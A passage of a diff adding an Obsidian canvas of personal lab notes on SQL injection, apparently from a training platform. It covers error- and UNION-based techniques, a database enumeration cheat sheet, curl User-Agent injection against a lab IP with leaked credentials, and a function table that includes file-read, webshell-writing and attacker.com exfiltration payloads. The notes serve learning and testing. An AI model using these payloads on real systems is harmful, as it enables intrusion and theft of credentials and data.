+      "id": "7d97c0abc7b973b3",
+      "type": "file",
+      "file": "images/Pasted image 20261107100157.png",
+      "x": 3959,
+      "y": -4540,
+      "width": 718,
+      "height": 402
+    },
+    {
+      "id": "62b8a0c96e2d580c",
+      "type": "text",
+      "text": "## Error-Based SQL Injection\n\nThe attacker deliberately breaks the query so the database returns an error message. If the app shows that raw error, it can leak useful details such as the database type, table names, column names, or even actual data.\n\n### Basic example\n\nSuppose a page loads a product like this:\n\n```\nhttps://shop.com/product?id=5\n```\n\nThe backend builds:\n\n```sql\nSELECT * FROM products WHERE id = 5\n```\n\nThe attacker adds a single quote:\n\n```\nhttps://shop.com/product?id=5'\n```\n\nThe query becomes:\n\n```sql\nSELECT * FROM products WHERE id = 5'\n```\n\nThe stray quote breaks the syntax, and the page may show something like:\n\n```\nYou have an error in your SQL syntax; check the manual that corresponds\nto your MySQL server version near ''' at line 1\n```\n\nFrom this one error the attacker learns:\n\n- The input is not sanitized (it’s injectable)\n- The database is **MySQL**\n- Where in the query their input lands\n\n### Types of error-based SQLi\n\n**1. Syntax errors**  \nBreaking the query with a quote (`'`), bracket, or incomplete keyword. This is mainly used to _confirm_ a vulnerability and identify the database type from the error format, since MySQL, Oracle, and SQL Server all word their errors differently.\n\n**2. Type conversion (data type mismatch) errors**  \nThe attacker forces the database to convert text into a number. The conversion fails, and the error message includes the text being converted, which can be real data. For example, in SQL Server, trying to cast a string like a table name to an integer produces an error such as:\n\n```\nConversion failed when converting the nvarchar value 'users' to data type int.\n```\n\nThe database just leaked the name `users` through its own error.\n\n**3. Function-based errors**  \nSome databases have built-in functions that fail when given bad input, and the error text includes the result of a subquery. MySQL’s `EXTRACTVALUE()` and `UPDATEXML()` are well-known examples. The attacker nests a query inside them, and the data appears inside the error message.\n\n### When the error doesn’t show on the page\n\nSometimes the page looks normal, or shows only a generic message like “Something went wrong,” but the detailed error is still there. This happens when the developer hides errors visually but the server still sends them. You can find them in:\n\n- **The HTTP response body:** the error may be in the raw HTML but hidden using CSS (`display:none`) or placed inside an HTML comment (`<!-- error ... -->`).\n- **The page source:** “View Page Source” can reveal text the browser doesn’t render.\n- **Response headers:** some apps put debug info in custom headers.\n- **JSON/API responses:** an API may return `{\"status\":\"error\",\"debug\":\"SQL syntax error near...\"}` while the front-end only shows “Failed.”\n\nTo see these, use your browser’s **Developer Tools → Network tab**, or an intercepting proxy like **Burp Suite**, and read the full response instead of just what’s displayed. This is why testers always check the raw response and not only the visible page.",
+      "x": 3959,
+      "y": -5387,
+      "width": 718,
+      "height": 678
+    },
+    {
+      "id": "48c0b35760e638c2",
+      "type": "file",
+      "file": "images/Pasted image 20261106230155.png",
+      "x": 1160,
+      "y": -5589,
+      "width": 766,
+      "height": 300
+    },
+    {
+      "id": "9bed6e1022ebb23f",
+      "type": "text",
+      "text": "## UNION-Based SQL Injection\n\nSQL’s `UNION` operator combines the results of two separate `SELECT` queries into one result set. In UNION-based SQLi, the attacker appends their own `SELECT` to the application’s original query, so data from a completely different table gets displayed right alongside the normal output, on the same page.\n\nThis only works where the app already shows query results back to the user (like a search results page or product listing), which is what makes it “in-band.”\n\n### Requirements for UNION to work\n\nFor `UNION` to succeed, two conditions must be met:\n\n1. **Same number of columns** in both queries.\n2. **Compatible data types** in each matching column position.\n\nIf these don’t match, the database throws an error instead of returning data — which is why attackers first have to “probe” for the right structure.\n\n### Step 1: Find the number of columns\n\n**Method A — ORDER BY**\n\n```\nhttps://shop.com/product?id=5 ORDER BY 1--\nhttps://shop.com/product?id=5 ORDER BY 2--\nhttps://shop.com/product?id=5 ORDER BY 3--\nhttps://shop.com/product?id=5 ORDER BY 4--   ← this one errors\n```\n\nThe last number that works (3, here) tells you the original query has 3 columns.\n\n**Method B — UNION SELECT NULL**\n\n```\nhttps://shop.com/product?id=5 UNION SELECT NULL--\nhttps://shop.com/product?id=5 UNION SELECT NULL,NULL--\nhttps://shop.com/product?id=5 UNION SELECT NULL,NULL,NULL--   ← this one works\n```\n\n`NULL` is used because it’s compatible with almost any data type, so it avoids type-mismatch errors while you’re still just counting columns.\n\n### Step 2: Find which columns are reflected on the page\n\nNot every column is necessarily displayed on the page. The attacker replaces the `NULL`s with marker values to see which ones appear:\n\n```\nhttps://shop.com/product?id=5 UNION SELECT 1,2,3--\n```\n\nIf the page shows “2” somewhere in the product name field, that means column 2 is the one visible — that’s where to put stolen data.\n\n### Step 3: Extract real data\n\nNow the attacker replaces the marker with an actual query against another table:\n\n```\nhttps://shop.com/product?id=5 UNION SELECT username, password, 3 FROM users--\n```\n\nIf column 2 was the one being displayed on the page, the page now shows usernames and passwords from the `users` table instead of normal product info.\n\n### Combining multiple columns into one (when column count is tight)\n\nIf only one column is reflected, attackers often merge several pieces of data into it using string concatenation, so one visible field reveals multiple fields at once. For example, in MySQL:\n\n```\nhttps://shop.com/product?id=5 UNION SELECT CONCAT(username,':',password),2,3 FROM users--\n```\n\n### Finding table/column names first (if unknown)\n\nAttackers often query the database’s own metadata first, since real systems rarely have obvious table names:\n\n```sql\nUNION SELECT table_name, 2, 3 FROM information_schema.tables--\nUNION SELECT column_name, 2, 3 FROM information_schema.columns WHERE table_name='users'--\n```\n\n`information_schema` is a built-in schema (in MySQL, PostgreSQL, SQL Server) that lists every table and column in the database — essentially a map an attacker can read without permission checks on the data itself.\n\n### Why it’s effective\n\nUnlike error-based SQLi, which leaks data piece-by-piece through error text, UNION-based SQLi can pull out entire rows and columns directly into the normal page output, making it one of the fastest ways to exfiltrate large amounts of data once the column count is known.",
+      "x": 4922,
+      "y": -5410,
+      "width": 661,
+      "height": 725
+    },
+    {
+      "id": "1f5a22d9ea85c9dd",
+      "type": "file",
+      "file": "images/Pasted image 20261106225428.png",
+      "x": 2199,
+      "y": -5349,
+      "width": 1693,
+      "height": 640
+    },
+    {
+      "id": "35348ba90b354d3d",
+      "type": "file",
+      "file": "images/Pasted image 20261106230909.png",
+      "x": 1064,
+      "y": -5029,
+      "width": 959,
+      "height": 581
+    },
+    {
+      "id": "0e24b2d73e7f9cb0",
+      "type": "text",
+      "text": "#           SQL Injection",
+      "x": -700,
+      "y": -4550,
+      "width": 220,
+      "height": 60
+    },
+    {
+      "id": "dce3c5d0cc9f03a4",
+      "type": "text",
+      "text": "",
+      "x": 760,
+      "y": -4560,
+      "width": 50,
+      "height": 70
+    },
+    {
+      "id": "4d348afca11a36f3",
+      "type": "text",
+      "text": "```bash\n curl -H \"User-Agent: ' UNION SELECT username, password FROM user; # \" http://10.66.133.28/httpagent/\n```",
+      "x": -195,
+      "y": 5177,
+      "width": 875,
+      "height": 85
+    },
+    {
+      "id": "f233db12877067c8",
+      "type": "file",
+      "file": "images/Pasted image 20261109122935.png",
+      "x": 243,
+      "y": 5464,
+      "width": 1742,
+      "height": 360
+    },
+    {
+      "id": "4b578a6a71f854ec",
+      "type": "file",
+      "file": "images/Pasted image 20261109122610.png",
+      "x": -2000,
+      "y": 5219,
+      "width": 1331,
+      "height": 360
+    },
+    {
+      "id": "8c6613d53f8f7a6d",
+      "type": "text",
+      "text": "# SQL Injection — Database Enumeration Cheat Sheet\n\nA complete reference for enumerating a database through SQL injection: confirming the injection, counting columns, and walking from database → tables → columns → data, with fallbacks for when `information_schema` isn't available.\n\n---\n\n## 1. The General Enumeration Flow\n\n```\n1. Confirm the injection works\n2. Find the number of columns\n3. Find which column(s) are reflected on the page\n4. Identify the DBMS type and version\n5. Get the current database name\n6. List all tables in that database\n7. List all columns in the target table\n8. Dump the data\n```\n\n---\n\n## 2. Step 1 — Confirm the Injection\n\n```sql\n' OR '1'='1\n' OR 1=1--\n' AND 1=1--      -- true, should behave normally\n' AND 1=2--      -- false, should behave differently\n```\n\nIf behavior changes between the true/false versions, the input is injectable.\n\n---\n\n## 3. Step 2 — Find the Number of Columns\n\n**Method A — ORDER BY** (binary search is fine too)\n\n```sql\n1 ORDER BY 1--\n1 ORDER BY 2--\n1 ORDER BY 3--\n1 ORDER BY 4--   -- errors here → query has 3 columns\n```\n\n**Method B — UNION SELECT NULL**\n\n```sql\n1 UNION SELECT NULL--\n1 UNION SELECT NULL,NULL--\n1 UNION SELECT NULL,NULL,NULL--   -- works → 3 columns\n```\n\n`NULL` is used because it's compatible with virtually any column data type, avoiding type-mismatch errors while you're just counting.\n\n---\n\n## 4. Step 3 — Find the Reflected Column(s)\n\n```sql\n0 UNION SELECT 1,2,3--\n```\n\n- Use an `id` that doesn't exist (`0`, `-1`, `99999`) so the original query returns **no rows**, forcing the app to display your injected row instead of burying it behind real data.\n- Whichever number(s) appear on the page tell you which column position(s) are visible — that's where you'll place your real queries.\n\n---\n\n## 5. Step 4 — Identify the DBMS\n\nDifferent databases word errors and support different functions, so identifying the engine early saves time.\n\n| DBMS       | Version function               | Fingerprint clue                                                  |\n| ---------- | ------------------------------ | ----------------------------------------------------------------- |\n| MySQL      | `version()` or `@@version`     | Errors mention \"MySQL server version\"                             |\n| PostgreSQL | `version()`                    | Errors mention \"PostgreSQL\"                                       |\n| SQL Server | `@@version`                    | Errors mention \"Microsoft SQL Server\", uses `+` for string concat |\n| Oracle     | `SELECT banner FROM v$version` | Uses `                                                            |\n| SQLite     | `sqlite_version()`             | Errors mention \"SQLite\", no `information_schema`                  |\n\nExample:\n\n```sql\n0 UNION SELECT 1,2,version()--\n```\n\n---\n\n## 6. Step 5 — Get the Current Database Name\n\n|DBMS|Query|\n|---|---|\n|MySQL|`SELECT database()`|\n|PostgreSQL|`SELECT current_database()`|\n|SQL Server|`SELECT DB_NAME()`|\n|Oracle|`SELECT ora_database_name FROM dual` (or `global_name`)|\n|SQLite|N/A — single file, no concept of multiple DBs|\n\n```sql\n0 UNION SELECT 1,2,database()--\n```\n\n---\n\n## 7. Step 6 — List Tables (Standard: `information_schema`)\n\n`information_schema` is a built-in metadata database that exists on MySQL, PostgreSQL, and SQL Server. Every user can read it for objects they have access to. It stores _data about data_ — every database, table, and column visible to the current user.\n\n```sql\n0 UNION SELECT 1,2,group_concat(table_name) \nFROM information_schema.tables \nWHERE table_schema = 'sqli_one'--\n```\n\n|Concept|Meaning|\n|---|---|\n|`information_schema.tables`|Table listing every table, tagged with its parent database|\n|`table_schema`|Column meaning \"database name\" in this context|\n|`table_name`|The actual table name|\n|`group_concat()`|Merges multiple rows into one comma-separated string (MySQL only — see §10 for other DBMS)|\n\n---\n\n## 8. Step 7 — List Columns\n\n```sql\n0 UNION SELECT 1,2,group_concat(column_name) \nFROM information_schema.columns \nWHERE table_name = 'staff_users'--\n```\n\n|Concept|Meaning|\n|---|---|\n|`information_schema.columns`|Lists every column, tagged with its parent table|\n|`table_name` (filter)|Narrows results to one specific table|\n|`column_name`|The actual column name returned|\n\nTip: narrow further with `AND table_schema = 'dbname'` if the same table name exists in multiple databases.\n\n---\n\n## 9. Step 8 — Dump the Data\n\n```sql\n0 UNION SELECT 1,2,group_concat(username,':',password SEPARATOR '<br>') \nFROM staff_users--\n```\n\n|Piece|Purpose|\n|---|---|\n|`group_concat(col1,':',col2 SEPARATOR '<br>')`|Joins **columns** within a row (`username:password`) and joins **rows** together with a custom separator|\n|`':'`|Literal separator between field values in the same row|\n|`SEPARATOR '<br>'`|Puts each row on its own line when rendered in HTML|\n\n---\n\n## 10. information_schema / Equivalents Across Databases\n\n|Task|MySQL|PostgreSQL|SQL Server|\n|---|---|---|---|\n|Current DB|`database()`|`current_database()`|`DB_NAME()`|\n|Version|`version()`|`version()`|`@@version`|\n|List tables|`information_schema.tables`|`information_schema.tables`|`information_schema.tables`|\n|List columns|`information_schema.columns`|`information_schema.columns`|`information_schema.columns`|\n|String aggregation|`group_concat(col)`|`string_agg(col, ',')`|`STRING_AGG(col, ',')`|\n|String concat|`concat(a,b)` or `CONCAT()`|`a \\| b`|`a + b`|\n|Comment syntax|`--` or `#`|`--`|`--`|\n\n---\n\n## 11. When `information_schema` Isn't Available\n\nHappens with: old MySQL (pre-5.0), restricted low-privilege users, non-standard engines, or WAFs blocking the keyword.\n\n### a) Use the DBMS's own metadata tables\n\n|Database|Metadata source|\n|---|---|\n|**Oracle**|`all_tables`, `all_tab_columns`, `user_tables`, `user_tab_columns`|\n|**SQLite**|`sqlite_master` (columns: `type`, `name`, `sql`)|\n|**MS Access**|`MSysObjects` (often blocked for normal users)|\n|**PostgreSQL (legacy)**|`pg_catalog.pg_tables`, `pg_catalog.pg_attribute`|\n\n```sql\n-- Oracle\nUNION SELECT table_name, NULL FROM all_tables--\nUNION SELECT column_name, NULL FROM all_tab_columns WHERE table_name='USERS'--\n\n-- SQLite (sql column holds the literal CREATE TABLE statement)\nUNION SELECT name, sql FROM sqlite_master WHERE type='table'--\n```\n\n### b) Guess common table/column names\n\n**Common tables:**\n\n```\nusers, user, admin, admins, accounts, login, members, staff,\ncustomers, employees, credentials, auth, people\n```\n\n**Common columns:**\n\n```\nusername, user, email, password, passwd, pwd, pass, id, uid\n```\n\n```sql\n0 UNION SELECT 1,2,3 FROM users--        -- no error → table exists\n0 UNION SELECT username,password,3 FROM users--\n```\n\nUsually automated with a wordlist via **sqlmap** or **Burp Intruder**.\n\n### c) Confirm existence blindly (no metadata access needed)\n\n```sql\n' AND (SELECT COUNT(*) FROM users) > 0--\n' AND (SELECT COUNT(*) FROM users WHERE username='admin') > 0--\n```\n\nTrue/false page behavior confirms a guessed table/column/value exists, without ever reading schema data directly.\n\n### d) Let error messages leak names\n\nIf raw errors are shown, the DB often names the object itself:\n\n```\nUnknown column 'xyz' in 'field list'        → column name wrong (MySQL)\nTable 'sqli_one.xyz' doesn't exist          → also leaks the real database name\n```\n\n---\n\n## 12. Useful Built-in Functions (MySQL Reference)\n\n|Function|Returns|\n|---|---|\n|`database()`|Current database name|\n|`version()` / `@@version`|DB server version|\n|`current_user()`|Current DB account|\n|`@@hostname`|Server hostname|\n|`group_concat(col)`|All row values of `col`, joined into one string|\n|`concat(a,b,...)`|Joins values within a single row|\n|`user()`|Same as `current_user()` in most contexts|\n\n---\n\n## 13. Quick Mental Model\n\nThink of `information_schema` as the database's own **directory listing** — like running `ls` across every database and table on the server before opening a single file. Enumeration is walking that directory top-down:\n\n**database → tables → columns → rows**\n\nWhen that directory isn't accessible, you fall back to the DBMS's own equivalent (`all_tables`, `sqlite_master`, etc.), blind true/false confirmation, or educated guessing with wordlists.\n\n---\n\n## 14. Full Working Example Chain (MySQL)\n\n```sql\n-- 1. Column count\n1 ORDER BY 3--\n1 ORDER BY 4--                                                  -- errors → 3 columns\n\n-- 2. Force injected row to display\n0 UNION SELECT 1,2,3--\n\n-- 3. DBMS version\n0 UNION SELECT 1,2,version()--\n\n-- 4. Current database\n0 UNION SELECT 1,2,database()--\n\n-- 5. List tables\n0 UNION SELECT 1,2,group_concat(table_name) \n  FROM information_schema.tables WHERE table_schema=database()--\n\n-- 6. List columns of target table\n0 UNION SELECT 1,2,group_concat(column_name) \n  FROM information_schema.columns WHERE table_name='staff_users'--\n\n-- 7. Dump data\n0 UNION SELECT 1,2,group_concat(username,':',password SEPARATOR '<br>') \n  FROM staff_users--\n```",
+      "x": 6962,
+      "y": -6480,
+      "width": 560,
+      "height": 1120
+    },
+    {
+      "id": "9a0e9fe53682bfb8",
+      "type": "text",
+      "text": "## In-Band\n\nIn-band SQL injection is an attack where the attacker sends malicious SQL through a website’s input (like a login box or search bar) and sees the results in that same place, on the page itself.\n\nIt works because some apps paste what you type directly into a database query. If the app doesn’t treat your input as plain data, the database may run it as SQL code. For example, instead of typing a normal username, an attacker types something that changes the meaning of the query.\n\n“In-band” just means the attack and the stolen results travel through the same channel. There are two common kinds:\n\n1. **Error-based:** the attacker causes the database to throw an error, and the error message accidentally reveals information like table names or the database version.\n2. **UNION-based:** the attacker uses SQL’s `UNION` to attach a second query to the original one, so data from another table shows up in the page’s normal output.\n\nIt’s dangerous because it can expose private data, let someone log in without a password, or change and delete records.",
+      "x": 3677,
+      "y": -6303,
+      "width": 1000,
+      "height": 417
+    },
+    {
+      "id": "bb34aea8031a8e73",
+      "type": "text",
+      "text": "## SQL Injection\n\nA SQL injection attack is a web application attack in which the attacker “injects” SQL statements with malicious SQL commands to manipulate or access application data, whether sensitive or public. These attacks leverage areas in web applications that ask for user input. If user inputs in an app are not properly sanitized through input validation, an attacker can use a SQL injection attack to gain access to the associated app datastore.",
+      "x": 2612,
+      "y": -6063,
+      "width": 867,
+      "height": 177
+    },
+    {
+      "id": "dbe28d700170b191",
+      "type": "file",
+      "file": "images/Pasted image 20261106230428.png",
+      "x": 1399,
+      "y": -6129,
+      "width": 286,
+      "height": 267
+    },
+    {
+      "id": "ae7827b2b34cc15a",
+      "type": "text",
+      "text": "",
+      "x": 5659,
+      "y": -5776,
+      "width": 50,
+      "height": 50
+    },
+    {
+      "id": "15c45ce06778e76d",
+      "type": "text",
+      "text": "# SELECT * FROM logins WHERE username=\"==🔴admin\" OR \"1\"=\"1==\" AND password=\"==🔴admin123==\"",
+      "x": 944,
+      "y": -5734,
+      "width": 1197,
+      "height": 50
+    },
+    {
+      "id": "2c1400eb7657d746",
+      "type": "file",
+      "file": "images/Pasted image 20261107100432.png",
+      "x": 4822,
+      "y": -4468,
+      "width": 603,
+      "height": 280
+    },
+    {
+      "id": "cedfb3c31c26f180",
+      "type": "file",
+      "file": "images/Pasted image 20261107100549.png",
+      "x": 4822,
+      "y": -4188,
+      "width": 602,
+      "height": 310
+    },
+    {
+      "id": "9ce7ef92e5820438",
+      "type": "text",
+      "text": "```bash\ncurl -H \"User-Agent: '\" http://10.66.133.28/httpagent/\n```",
+      "x": -1646,
+      "y": 5740,
+      "width": 625,
+      "height": 80
+    },
+    {
+      "id": "7e0d22a82ccb69d5",
+      "type": "text",
+      "text": "## Why `id=0` Behaves Differently in UNION-Based SQLi\n\n**Query with `id=1`:**\n\n```sql\nselect * from article where id = 1 UNION select NULL,NULL,database();\n```\n\n- Returns **2 rows**: the real article (id=1) + the injected row (`NULL,NULL,database()`)\n- App displays only the **first row** → shows the real article\n- Injected row exists in the result set but is never shown\n\n**Query with `id=0`:**\n\n```sql\nselect * from article where id = 0 UNION select NULL,NULL,database();\n```\n\n- `id = 0` matches **no real article** → first part returns 0 rows\n- Only row left = the **injected row**\n- App is forced to display it since it’s the only row available\n\n**Result breakdown for `id=0`:**\n\n|Field on page|Value|Source|\n|---|---|---|\n|Title|`null`|1st `NULL`|\n|Article ID|`null`|2nd `NULL`|\n|Content|`sqli_one`|`database()` → actual DB name|\n\n### Key takeaway\n\n- Use an `id` that **doesn’t exist** (e.g. `0`, `-1`, `99999`) so the original query returns nothing.\n- This forces the app to display the **injected row** instead of hiding it behind real data.\n- Standard trick for extracting data via UNION-based SQLi.",
+      "x": 4839,
+      "y": -6434,
+      "width": 765,
+      "height": 460
+    },
+    {
+      "id": "8d2470477f001779",
+      "type": "file",
+      "file": "images/Pasted image 20261107100959.png",
+      "x": 5659,
+      "y": -4492,
+      "width": 617,
+      "height": 325
+    },
+    {
+      "id": "82f1d6eedf1cbe29",
+      "type": "file",
+      "file": "images/Pasted image 20261107101116.png",
+      "x": 5659,
+      "y": -4167,
+      "width": 617,
+      "height": 313
+    },
+    {
+      "id": "fafbf750292b9c2c",
+      "type": "text",
+      "text": "```html\n<p class='text-gray-600 text-sm mb-4'>Generated SQL Query: <span class='text-red-500'>SELECT * FROM logs WHERE user_Agent = '' UNION SELECT username, password FROM user; #'</span></p><div class='p-4 bg-gray-100 rounded shadow mb-4'><p class='font-bold'>id: <span class='text-gray-700'>bob</span></p><p class='font-bold'>user_Agent: <span class='text-gray-700'>bob@123</span></p></div><div class='p-4 bg-gray-100 rounded shadow mb-4'><p class='font-bold'>id: <span class='text-gray-700'>attacker</span></p><p class='font-bold'>user_Agent: <span class='text-gray-700'>tesla</span></p>\n```",
+      "x": 687,
+      "y": 6136,
+      "width": 855,
+      "height": 197
+    },
+    {
+      "id": "deaab868b4c3b122",
+      "type": "file",
+      "file": "images/Pasted image 20261107102916.png",
+      "x": 6340,
+      "y": -6380,
+      "width": 399,
+      "height": 116
+    },
+    {
+      "id": "2a288ba799f29eac",
+      "type": "text",
+      "text": "https://website.thm/article?id=0 UNION SELECT 1,2,group_concat(table_name)  FROM information_schema.tables  WHERE table_schema = 'sqli_one'--",
+      "x": 6359,
+      "y": -5998,
+      "width": 362,
+      "height": 128
+    },
+    {
+      "id": "1ac020af66e5471f",
+      "type": "file",
+      "file": "images/Pasted image 20261107103243.png",
+      "x": 6340,
+      "y": -6131,
+      "width": 400,
+      "height": 116
+    },
+    {
+      "id": "299bc93be51910a5",
+      "type": "file",
+      "file": "images/Pasted image 20261107103755.png",
+      "x": 5812,
+      "y": -5740,
+      "width": 399,
+      "height": 116
+    },
+    {
+      "id": "70d393efd3871775",
+      "type": "text",
+      "text": "**1. `'` (single quote)**  \nBreaks the query if your input sits inside a quoted string. → Error = likely injectable.\n\n**2. `\"` (double quote)**  \nSame idea, for apps using double quotes instead. → Error = confirms quote style used.\n\n**3. `;--`**  \n`;` tries to end the query, `--` comments out the rest. → If the page behaves _differently_ (not an error, just different), it means the comment is working and cutting off the real query’s ending.\n\n**4. `OR 1=1`**  \n`1=1` is always true, so it forces the condition to match everything. → If you suddenly see more data, more rows, or a login bypass, your input is directly controlling the query’s logic.\n\n---\n\n### One-line summary of each\n\n|Payload|Tells you|\n|---|---|\n|`'`|Input goes into a SQL string → likely injectable|\n|`\"`|Which quote style the query uses|\n|`;--`|You can cut off the rest of the query|\n|`OR 1=1`|You can change what data the query matches|\n\n**Order of testing:** quote → breaks it → comment → controls it → `OR 1=1` → proves you can manipulate real logic, not just cause an error.",
+      "x": 6786,
+      "y": -5032,
+      "width": 594,
+      "height": 780
+    },
+    {
+      "id": "9c019f03432cf274",
+      "type": "text",
+      "text": "## SQL Injection Functions \n\n### 1. Database / Server Info Functions\n\n|Function|Example|What it returns|\n|---|---|---|\n|`database()`|`UNION SELECT 1,2,database()--`|Current database name|\n|`version()` / `@@version`|`UNION SELECT 1,2,version()--`|DB server version (e.g. `8.0.31`)|\n|`current_user()` / `user()`|`UNION SELECT 1,2,current_user()--`|The DB account the connection is using|\n|`@@hostname`|`UNION SELECT 1,2,@@hostname--`|Hostname of the DB server|\n|`@@datadir`|`UNION SELECT 1,2,@@datadir--`|File path where DB data is stored (useful for file-read attacks)|\n\n---\n\n### 2. Metadata Enumeration Functions\n\n|Function|Example|What it does|\n|---|---|---|\n|`information_schema.schemata`|`UNION SELECT schema_name,2,3 FROM information_schema.schemata--`|Lists all databases visible to current user|\n|`information_schema.tables`|`UNION SELECT table_name,2,3 FROM information_schema.tables WHERE table_schema='sqli_one'--`|Lists all tables in a given database|\n|`information_schema.columns`|`UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users'--`|Lists all columns in a given table|\n\n---\n\n### 3. String Aggregation (Multiple Rows → One String)\n\n|Function|Example|Explanation|\n|---|---|---|\n|`group_concat()` (MySQL)|`UNION SELECT 1,2,group_concat(username) FROM users--`|Merges many rows into **one comma-separated string**, so a single-column UNION output can display every row at once instead of only one|\n|`group_concat(col1,':',col2 SEPARATOR '<br>')`|`UNION SELECT 1,2,group_concat(username,':',password SEPARATOR '<br>') FROM users--`|Joins **two columns per row** with `:`, and separates **different rows** with `<br>` instead of a comma|\n|`string_agg()` (PostgreSQL)|`SELECT string_agg(username, ',') FROM users`|PostgreSQL’s equivalent of `group_concat()`|\n|`STRING_AGG()` (SQL Server)|`SELECT STRING_AGG(username, ',') FROM users`|SQL Server’s equivalent|\n\n---\n\n### 4. String Manipulation Functions\n\n|Function|Example|Explanation|\n|---|---|---|\n|`concat()`|`UNION SELECT 1,2,concat(username,':',password) FROM users--`|Joins values **within a single row** into one string (no row-merging, unlike `group_concat`)|\n|`substring()` / `substr()`|`AND SUBSTRING(username,1,1)='a'--`|Extracts part of a string — e.g. “give me the 1st character, 1 character long.” Core tool for **blind SQLi**, used to test one character at a time|\n|`length()`|`AND LENGTH(password)=8--`|Returns the length of a string — used in blind SQLi to first find how many characters to guess|\n|`like` (operator, not a function)|`WHERE username LIKE 'a%'`|Pattern match with wildcards (`%` = any characters) — the backbone of boolean-based blind enumeration|\n|`ascii()`|`AND ASCII(SUBSTRING(username,1,1))=97--`|Converts a character to its numeric ASCII code — used in blind SQLi instead of comparing letters directly, often faster for automated tools|\n\n---\n\n### 5. Conditional / Logic Functions\n\n|Function|Example|Explanation|\n|---|---|---|\n|`IF()` (MySQL)|`AND IF(1=1, SLEEP(5), 0)--`|Classic if/then/else — “if condition is true, do X, else do Y.” Core of time-based blind SQLi|\n|`CASE WHEN` (standard SQL)|`AND CASE WHEN (1=1) THEN SLEEP(5) ELSE 0 END--`|Same idea as `IF()`, but works across MySQL, PostgreSQL, and SQL Server (more portable)|\n\n---\n\n### 6. Time-Delay Functions (Time-Based Blind SQLi)\n\n|Function|DBMS|Example|\n|---|---|---|\n|`SLEEP(n)`|MySQL|`AND IF(1=1,SLEEP(5),0)--`|\n|`pg_sleep(n)`|PostgreSQL|`AND (SELECT CASE WHEN (1=1) THEN pg_sleep(5) END)--`|\n|`WAITFOR DELAY '0:0:n'`|SQL Server|`; WAITFOR DELAY '0:0:5'--`|\n|`DBMS_LOCK.SLEEP(n)`|Oracle|Requires special privileges; a heavy query is often used instead|\n\n---\n\n### 7. File / OS Interaction Functions (where permissions allow)\n\n|Function|Example|Explanation|\n|---|---|---|\n|`LOAD_FILE()` (MySQL)|`UNION SELECT LOAD_FILE('/etc/passwd'),2,3--`|Reads a file from the DB server’s filesystem|\n|`INTO OUTFILE` (MySQL)|`UNION SELECT 1,2,3 INTO OUTFILE '/var/www/shell.php'--`|Writes query output to a file on the server (can be used to drop a webshell)|\n|`xp_cmdshell` (SQL Server)|`EXEC xp_cmdshell 'whoami'--`|Runs an actual OS command through the database (if enabled)|\n|`xp_dirtree` (SQL Server)|`EXEC master..xp_dirtree '\\\\attacker.com\\share'--`|Triggers a DNS lookup to a remote path — used for OOB exfiltration|\n\n---\n\n### 8. Out-of-Band Exfiltration Helpers\n\n|Function|Example|Explanation|\n|---|---|---|\n|`LOAD_FILE()` + `CONCAT()` (MySQL)|`LOAD_FILE(CONCAT('\\\\\\\\',(SELECT database()),'.attacker.com\\\\share'))`|Smuggles data (here, the database name) into a DNS lookup by embedding it in a UNC path|\n|`UTL_HTTP.REQUEST` (Oracle)|`SELECT UTL_HTTP.REQUEST('http://attacker.com/'\\|(SELECT user FROM dual))FROM dual`|Makes an outbound HTTP request carrying stolen data in the URL|\n|`UTL_INADDR.GET_HOST_ADDRESS` (Oracle)|`SELECT UTL_INADDR.GET_HOST_ADDRESS((SELECT user FROM dual)\\|'.attacker.com')FROM dual`|Triggers DNS resolution, same idea as MySQL’s `LOAD_FILE` trick|\n\n---\n\n### 9. Error-Forcing Functions (Error-Based SQLi)\n\n|Function|DBMS|Example|Explanation|\n|---|---|---|---|\n|`EXTRACTVALUE()`|MySQL|`AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database())))--`|Designed for XML parsing, but throws an error containing your subquery’s result when given invalid XPath — leaks data through the error message|\n|`UPDATEXML()`|MySQL|`AND UPDATEXML(1,CONCAT(0x7e,(SELECT database())),1)--`|Same trick as `EXTRACTVALUE()`, different function|\n|`CAST()` / `CONVERT()`|SQL Server|`AND 1=CONVERT(int,(SELECT @@version))--`|Forces a type-conversion error that includes the queried value in the error text|\n\n---\n\n### 10. Row-Limiting / Pagination Functions\n\n|Function|Example|Explanation|\n|---|---|---|\n|`LIMIT n` (MySQL/PostgreSQL)|`SELECT username FROM users LIMIT 1`|Restricts results to 1 row — often needed because subqueries used inside conditions must return exactly one value|\n|`TOP n` (SQL Server)|`SELECT TOP 1 username FROM users`|Same purpose as `LIMIT`, SQL Server syntax|\n|`ROWNUM` (Oracle)|`SELECT username FROM users WHERE ROWNUM=1`|Same purpose, Oracle syntax|\n\n---\n\n### Quick Mental Grouping\n\n|Goal|Functions to reach for|\n|---|---|\n|“What database/version am I in?”|`database()`, `version()`, `current_user()`|\n|“What tables/columns exist?”|`information_schema.tables/columns`|\n|“Show me many rows in one line”|`group_concat()` / `string_agg()` / `STRING_AGG()`|\n|“Test one character at a time”|`substring()`, `ascii()`, `like`|\n|“Make it pause if true”|`IF()`, `CASE WHEN`, `SLEEP()`/`pg_sleep()`/`WAITFOR DELAY`|\n|“Leak data through an error”|`extractvalue()`, `updatexml()`, `convert()`|\n|“Send data somewhere external”|`load_file()` + `concat()`, `xp_dirtree`, `UTL_HTTP.REQUEST`|",
+      "x": 6660,
+      "y": -3977,
+      "width": 840,
+      "height": 1337
+    },
+    {
+      "id": "9533d7bb3c28525a",
+      "type": "file",
+      "file": "images/Pasted image 20261107101549.png",
+      "x": 5782,
+      "y": -6380,
+      "width": 460,
+      "height": 249
+    },
+    {
+      "id": "9e23a2a8d481133f",
+      "type": "file",
+      "file": "images/Pasted image 20261107101528.png",
+      "x": 5782,
+      "y": -6131,
+      "width": 460,
+      "height": 261
+    },
+    {
+      "id": "3cf7924e7a07f945",
+      "type": "file",
+      "file": "images/Pasted image 20261107103454.png",
+      "x": 6335,
+      "y": -5740,
+      "width": 410,
+      "height": 118
+    },
+    {
+      "id": "cd59509ddc35d188",
+      "type": "text",
+      "text": "https://website.thm/article?id=0 UNION SELECT 1,2,group_concat(column_name)  FROM information_schema.columns WHERE table_schema = 'sqli_one'--",
+      "x": 6361,
+      "y": -5604,
+      "width": 369,
+      "height": 137
+    },
+    {
+      "id": "481c291bc7cc6a71",
+      "type": "text",
+      "text": "https://website.thm/article?id=0 UNION SELECT 1,2,group_concat(username,password)  FROM staff_users ",
+      "x": 5842,
+      "y": -5595,
+      "width": 320,
+      "height": 115
+    },
+    {
+      "id": "0f246ed53e4f08f6",
